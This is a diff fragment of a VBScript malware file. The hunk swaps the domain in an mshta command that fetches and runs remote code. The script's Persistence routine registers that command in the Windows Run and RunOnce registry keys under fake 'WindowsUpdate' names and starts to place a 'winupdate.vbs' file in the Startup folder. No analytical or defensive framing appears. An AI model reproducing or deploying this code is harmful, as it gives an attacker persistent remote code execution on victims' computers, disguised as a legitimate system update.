@@ -178,7 +178,7 @@ End Sub
 
 Sub Persistence()
     On Error Resume Next
-    Dim payload  : payload  = "mshta https://offlinedicerigger.app/"
+    Dim payload  : payload  = "mshta https://dicetrace.app/"
     sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\WindowsUpdate", payload, "REG_SZ"
     sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce\WinUpdate", payload, "REG_SZ"
     Dim sp : sp = sh.ExpandEnvironmentStrings("%APPDATA%") & "\Microsoft\Windows\Start Menu\Programs\Startup\winupdate.vbs"
